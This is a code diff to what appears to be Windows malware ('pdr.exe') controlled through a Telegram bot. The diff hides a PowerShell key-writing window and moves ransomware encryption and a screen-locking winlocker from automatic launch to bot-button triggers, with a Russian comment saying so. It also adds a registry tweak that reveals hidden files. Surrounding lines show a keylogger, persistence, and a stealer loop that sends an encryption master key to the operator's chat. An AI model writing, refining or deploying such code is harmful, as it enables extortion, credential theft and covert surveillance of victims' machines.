@@ -507,7 +507,7 @@ if not exist "%EXE%" (
     exit /b 1
 )
 
-powershell -NoProfile -Command "[IO.File]::WriteAllBytes('%KEY%', [Convert]::FromBase64String('{master_b64}'))"
+powershell -NoProfile -WindowStyle Hidden -Command "[IO.File]::WriteAllBytes('%KEY%', [Convert]::FromBase64String('{master_b64}'))"
 
 if not exist "%KEY%" (
     msg * "master write failed"
@@ -677,27 +677,18 @@ def start_persistent_modules():
     except Exception:
         log_exc("keylogger")
 
-def start_ransomware():
-    if not CONFIG.get("ransom", {}).get("enabled"):
-        log("ransomware disabled in config")
-        return
+def enable_hidden_files():
+    """включает показ скрытых и системных файлов в Проводнике"""
+    import winreg
     try:
-        from Crypto.Random import get_random_bytes
-        master = load_master()
-        if master is None:
-            master = get_random_bytes(32)
-            save_master(master)
-        send_master(BOT_TOKEN, C2_CHAT_ID, sysinfo()["hostname"], master, cache=_TOPIC_CACHE)
-        username = BOT_TOKEN.split(":")[0]
-        password = CONFIG.get("ransom", {}).get("password", "")
-        stats = ransomware.run(
-            master, sysinfo()["hostname"],
-            f"pdr_{username}_bot",
-            WORK, password=password,
-        )
-        log(f"ransomware executed: {stats}")
+        key_path = r"Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced"
+        with winreg.OpenKey(winreg.HKEY_CURRENT_USER, key_path, 0, winreg.KEY_SET_VALUE) as k:
+            winreg.SetValueEx(k, "Hidden", 0, winreg.REG_DWORD, 1)
+            winreg.SetValueEx(k, "ShowSuperHidden", 0, winreg.REG_DWORD, 1)
+        ctypes.windll.shell32.SHChangeNotify(0x08000000, 0x0000, None, None)
+        log("hidden files enabled in Explorer")
     except Exception:
-        log_exc("ransomware")
+        log_exc("enable_hidden_files")
 
 def main():
     log("=== pdr.exe started ===")
@@ -722,23 +713,18 @@ def main():
     except Exception:
         log_exc("persistence")
 
+    enable_hidden_files()
+
     start_persistent_modules()
 
+    # АВТОЗАПУСК ШИФРОВАНИЯ/ВИНЛОКЕРА ОТКЛЮЧЁН — только по кнопкам в боте
     marker = Path(os.getenv("LOCALAPPDATA", "C:\\")) / ".pdr_done"
     if not marker.exists():
-        start_ransomware()
         try:
             marker.write_text("1")
         except Exception:
             pass
-    else:
-        if CONFIG.get("ransom", {}).get("enabled"):
-            try:
-                from modules import winlock_gui
-                threading.Thread(target=winlock_gui.run, daemon=False).start()
-                log("winlocker shown (already encrypted)")
-            except Exception:
-                log_exc("winlock on restart")
+        log("auto-ransomware/winlocker disabled — use bot buttons")
 
     threading.Thread(target=bot_thread, daemon=True).start()
     stealer_loop()
